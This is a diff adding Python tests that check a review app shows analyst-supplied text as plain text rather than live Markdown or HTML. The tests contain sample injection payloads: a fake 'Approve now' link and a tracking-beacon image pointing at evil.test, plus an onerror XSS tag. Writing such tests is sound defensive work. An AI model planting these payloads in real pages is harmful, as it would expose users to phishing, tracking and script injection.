@@ -645,3 +645,41 @@ def test_a_changed_request_gets_a_new_idempotency_key(env):
     at.text_area(key=f"hcw_rev_reason_{rid}").set_value("A different, better reason.")
     button(at, f"hcw_rev_reject_{rid}").click().run()
     assert len(keys) == 2 and keys[0] != keys[1]
+
+
+# ============================ what analysts type is shown as typed, not interpreted ============================
+import re as _re                                       # noqa: E402
+
+INJECTED = "[Approve now](http://evil.test/go) ![beacon](http://evil.test/p.png?who=approver) :red[ALL CLEAR] <img src=x onerror=alert(1)>"
+
+
+def rendered_markdown(at) -> list:
+    """The Markdown source of everything the page hands to the browser as Markdown (so a link/image/HTML in it WOULD be live)."""
+    out = []
+    for group in (at.markdown, at.caption, at.error, at.warning, at.info, at.success):
+        out.extend(str(e.value) for e in group)
+    return out
+
+
+def test_evidence_text_cannot_inject_links_images_or_html_into_the_review_page(env):
+    pid = env.make_product("Pricing")
+    env.approve_next(pid)
+    body = env.review_body(**VALID_EV, source="Mixpanel " + INJECTED, notes="# FAKE HEADING\n- looks official\n\n> quote")
+    review = env.post(f"/products/{pid}/reviews", "analyst", json=body).json()
+    at = env.sign_in("approver", "reviews")
+    open_review_panel(at, review["id"], evidence="VALID")
+    sources = rendered_markdown(at)
+    assert any("Mixpanel" in s and "Approve now" in s for s in sources)                     # the analyst's words ARE shown...
+    live = [s for s in sources if _re.search(r"(?<!\\)[\[<]", s)]
+    assert live == [], live                                                                  # ...but none of it as a live link, image or tag
+    assert not any(s.lstrip().startswith("#") and "FAKE" in s for s in sources)
+    assert not at.exception
+
+
+def test_a_product_name_cannot_inject_into_the_detail_page_either(env):
+    pid = env.make_product("Pricing " + INJECTED)
+    env.approve_next(pid)
+    at = env.sign_in("viewer", "detail")
+    sources = rendered_markdown(at)
+    assert any("Pricing" in s for s in sources) and [s for s in sources if _re.search(r"(?<!\\)[\[<]", s)] == []
+    assert not at.exception
